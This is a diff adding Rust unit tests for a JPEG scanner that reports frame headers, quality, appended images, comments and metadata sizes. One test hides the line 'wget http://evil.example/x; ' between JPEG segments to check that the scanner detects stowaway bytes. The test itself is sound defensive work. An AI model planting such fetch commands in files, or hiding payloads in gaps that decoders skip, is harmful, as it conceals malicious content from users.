@@ -1,4 +1,5 @@
 use super::*;
+use crate::scan::entropy;
 
 /// A 16-bit sample is two bytes: it sizes the decode at two bytes a
 /// pixel and counts in the statistics by its high byte.
@@ -384,4 +385,230 @@ fn oversized_encoded_metadata_segment_is_flagged_without_affecting_wrapped_text(
         .unwrap_or_default();
     assert!(feats.contains(&"xmp"));
     assert!(!feats.contains(&"encoded_metadata_segment"));
+}
+
+fn features(values: &Values) -> Vec<&str> {
+    values
+        .get("jpeg.features")
+        .and_then(|x| x.as_array())
+        .map(|a| a.iter().filter_map(|x| x.as_str()).collect())
+        .unwrap_or_default()
+}
+
+/// A scan header and a few entropy-coded bytes, for a stream that only has to
+/// be walked.
+fn with_scan(segments: &[(u8, Vec<u8>)], coded: &[u8]) -> Vec<u8> {
+    let mut jpeg = build_jpeg(segments);
+    jpeg.truncate(jpeg.len() - 2);
+    jpeg.extend([0xFF, 0xDA, 0, 8, 1, 1, 0, 0, 63, 0]);
+    jpeg.extend_from_slice(coded);
+    jpeg.extend([0xFF, 0xD9]);
+    jpeg
+}
+
+fn sof(marker: u8, factors: [u8; 3]) -> (u8, Vec<u8>) {
+    let [y, cb, cr] = factors;
+    (
+        marker,
+        vec![8, 0, 32, 0, 64, 3, 1, y, 0, 2, cb, 1, 3, cr, 1],
+    )
+}
+
+#[test]
+fn frame_header_is_reported() {
+    for (marker, factors, process, subsampling) in [
+        (0xC0, [0x11, 0x11, 0x11], "baseline", "4:4:4"),
+        (0xC2, [0x22, 0x11, 0x11], "progressive", "4:2:0"),
+        (0xC1, [0x21, 0x11, 0x11], "extended", "4:2:2"),
+        (0xC9, [0x22, 0x21, 0x21], "extended_arithmetic", "4:4:0"),
+        (0xC3, [0x21, 0x11, 0x12], "lossless", "2x1,1x1,1x2"),
+    ] {
+        let (v, m) = run(&with_scan(&[sof(marker, factors)], &[0x55; 64]));
+        assert_eq!(
+            v.get("jpeg.frame"),
+            Some(&json!({
+                "process": process, "precision": 8, "width": 64, "height": 32,
+                "components": 3, "subsampling": subsampling,
+            }))
+        );
+        assert_eq!(m.get("image.width"), Some(64.0));
+        assert_eq!(m.get("image.height"), Some(32.0));
+        assert_eq!(m.get("image.bit_depth"), Some(8.0));
+        assert_eq!(m.get("jpeg.scan_count"), Some(1.0));
+        assert_eq!(m.get("jpeg.scan_bytes"), Some(64.0));
+        assert_eq!(m.get("jpeg.bits_per_pixel"), Some(0.25));
+        // The scan is not a real one, and the reason is on record.
+        assert!(v.get("jpeg.limits").is_some());
+    }
+}
+
+/// Zero sampling factors divide nothing.
+#[test]
+fn zero_sampling_factors_are_harmless() {
+    let (v, _) = run(&with_scan(&[sof(0xC0, [0x22, 0x00, 0x00])], &[0; 8]));
+    assert!(v.get("jpeg.frame").unwrap().get("subsampling").is_none());
+}
+
+#[test]
+fn quality_is_recovered_from_the_luminance_table() {
+    let scaled = |scale: u16| -> Vec<u8> {
+        LUMINANCE
+            .iter()
+            .map(|&base| ((base * scale + 50) / 100).clamp(1, 255) as u8)
+            .collect()
+    };
+    for (scale, quality) in [(20, 90.0), (50, 75.0), (100, 50.0), (200, 25.0), (0, 100.0)] {
+        // Chroma first: the luminance table is the one numbered zero.
+        let mut body = vec![1u8];
+        body.extend([99u8; 64]);
+        body.push(0);
+        body.extend(scaled(scale));
+        let (v, m) = run(&build_jpeg(&[(0xDB, body)]));
+        assert_eq!(m.get("jpeg.quality"), Some(quality));
+        assert!(!features(&v).contains(&"custom_quantization"));
+    }
+    let mut sixteen_bit = vec![0x10u8];
+    sixteen_bit.extend(scaled(50).iter().flat_map(|&step| [0, step]));
+    let (_, m) = run(&build_jpeg(&[(0xDB, sixteen_bit)]));
+    assert_eq!(m.get("jpeg.quality"), Some(75.0));
+    let (v, m) = run(&build_jpeg(&[(0xDB, [vec![0u8], vec![7; 64]].concat())]));
+    assert!(m.get("jpeg.quality").is_some());
+    assert!(features(&v).contains(&"custom_quantization"));
+    let (_, m) = run(&build_jpeg(&[(0xDB, vec![0, 1, 2])]));
+    assert!(m.get("jpeg.quality").is_none());
+}
+
+/// A JPEG joined after the end of another is counted; marker bytes that do
+/// not form an image are not.
+#[test]
+fn appended_images_are_counted_whole() {
+    let image = with_scan(&[(0xFE, b"second".to_vec())], &[1, 2, 3]);
+    let first = with_scan(&[], &[9; 20]);
+    let mut joined = first.clone();
+    joined.extend(b"junk \xff\xd8\xff\xd9 junk");
+    joined.extend(&image);
+    joined.extend(&image);
+    let (v, m) = run(&joined);
+    assert_eq!(m.get("jpeg.appended_image_count"), Some(2.0));
+    assert_eq!(
+        m.get("jpeg.appended_image_bytes"),
+        Some(2.0 * image.len() as f64)
+    );
+    assert_eq!(m.get("jpeg.soi_count"), Some(3.0));
+    assert_eq!(
+        m.get("jpeg.trailing_bytes"),
+        Some((joined.len() - first.len()) as f64)
+    );
+    assert!(features(&v).contains(&"concatenated_jpegs"));
+    let (v, m) = run(&first);
+    assert_eq!(m.get("jpeg.appended_image_count"), Some(0.0));
+    assert!(features(&v).is_empty());
+}
+
+/// Decoders skip bytes between segments, so nobody sees what is there.
+#[test]
+fn bytes_between_segments_are_a_hole() {
+    let mut jpeg = vec![0xFF, 0xD8];
+    jpeg.extend(b"wget http://evil.example/x; ".repeat(20));
+    jpeg.extend(&build_jpeg(&[(0xFE, b"hello".to_vec())])[2..]);
+    let (v, m) = run(&jpeg);
+    assert!(m.get("media.gap_bytes").unwrap() >= 500.0);
+    assert_eq!(v.get("media.stowaway"), Some(&json!(["text"])));
+    assert_eq!(v.get("media.valid"), Some(&json!(false)));
+    // Any number of 0xFF may pad the space before a marker.
+    let mut filled = vec![0xFF, 0xD8];
+    filled.extend([0xFF; 300]);
+    filled.extend(&build_jpeg(&[(0xFE, b"hello".to_vec())])[2..]);
+    let (_, m) = run(&filled);
+    assert_eq!(m.get("media.gap_bytes"), Some(0.0));
+}
+
+#[test]
+fn every_comment_is_kept_whatever_its_encoding() {
+    let jpeg = build_jpeg(&[
+        (0xFE, b"caf\xe9 first".to_vec()),
+        (0xFE, b"second".to_vec()),
+    ]);
+    let (v, _) = run(&jpeg);
+    assert_eq!(v.get("jpeg.comment"), Some(&json!("second")));
+    assert_eq!(
+        v.get("jpeg.comments"),
+        Some(&json!(["caf\u{e9} first", "second"]))
+    );
+    let many: Vec<(u8, Vec<u8>)> = (0..300)
+        .map(|n| (0xFE, format!("comment {n}").into_bytes()))
+        .collect();
+    let (v, m) = run(&build_jpeg(&many));
+    assert_eq!(m.get("jpeg.com_count"), Some(300.0));
+    assert_eq!(v.get("jpeg.comment"), Some(&json!("comment 299")));
+    let listed = v.get("jpeg.comments").and_then(|x| x.as_array()).unwrap();
+    assert_eq!(listed.len(), MAX_LISTED_COMMENTS);
+    assert!(
+        v.get("jpeg.limits")
+            .unwrap()
+            .to_string()
+            .contains("comment-list")
+    );
+}
+
+/// Each kind of metadata is totalled by itself; `exif_size` is all of APP1.
+#[test]
+fn metadata_sizes_are_kept_apart() {
+    let exif = [b"Exif\0\0".as_slice(), &[0; 20]].concat();
+    let xmp = [b"http://ns.adobe.com/xap/1.0/\0".as_slice(), &[b' '; 71]].concat();
+    let extended = [
+        b"http://ns.adobe.com/xmp/extension/\0".as_slice(),
+        &[b'x'; 65],
+    ]
+    .concat();
+    let icc = [b"ICC_PROFILE\0\x01\x01".as_slice(), &[0; 128]].concat();
+    let mut irb = b"Photoshop 3.0\0".to_vec();
+    irb.extend(b"8BIM\x03\xed\0\0\0\0\0\x03abc\0");
+    irb.extend(b"8BIM\x04\x04\x04name\0\0\0\0\x05hello\0");
+    let (v, m) = run(&build_jpeg(&[
+        (0xE1, exif),
+        (0xE1, xmp),
+        (0xE1, extended),
+        (0xE2, icc),
+        (0xE2, b"MPF\0II".to_vec()),
+        (0xED, irb),
+        (0xDD, vec![0, 16]),
+    ]));
+    assert_eq!(m.get("jpeg.exif_bytes"), Some(26.0));
+    assert_eq!(m.get("jpeg.xmp_bytes"), Some(200.0));
+    assert_eq!(m.get("jpeg.exif_size"), Some(226.0));
+    assert_eq!(m.get("jpeg.icc_bytes"), Some(128.0));
+    assert_eq!(m.get("jpeg.iptc_bytes"), Some(5.0));
+    assert_eq!(m.get("jpeg.restart_interval"), Some(16.0));
+    assert!(m.get("jpeg.app_bytes").unwrap() > 400.0);
+    assert!(features(&v).contains(&"mpf"));
+}
+
+/// Viewers show an image that lost its last two bytes, and so do its
+/// statistics.
+#[test]
+fn a_missing_end_marker_does_not_cost_the_statistics() {
+    let whole = eob_run_scans(1);
+    let (_, expected) = run(&whole);
+    let (v, m) = run(&whole[..whole.len() - 2]);
+    assert!(features(&v).contains(&"missing_eoi"));
+    assert!(m.get("image.pixel_entropy").is_some());
+    assert_eq!(
+        m.get("image.pixel_entropy"),
+        expected.get("image.pixel_entropy")
+    );
+}
+
+/// Full ink is dark and no ink is paper, whichever way the file stores it.
+#[test]
+fn cmyk_converts_to_what_is_printed() {
+    let ink = [255, 0, 0, 0, 0, 0, 0, 255, 0, 0, 0, 0];
+    assert_eq!(
+        cmyk_to_rgb(&ink, true),
+        [0, 255, 255, 0, 0, 0, 255, 255, 255]
+    );
+    assert_eq!(
+        cmyk_to_rgb(&ink.map(|v| 255 - v), false),
+        cmyk_to_rgb(&ink, true)
+    );
 }
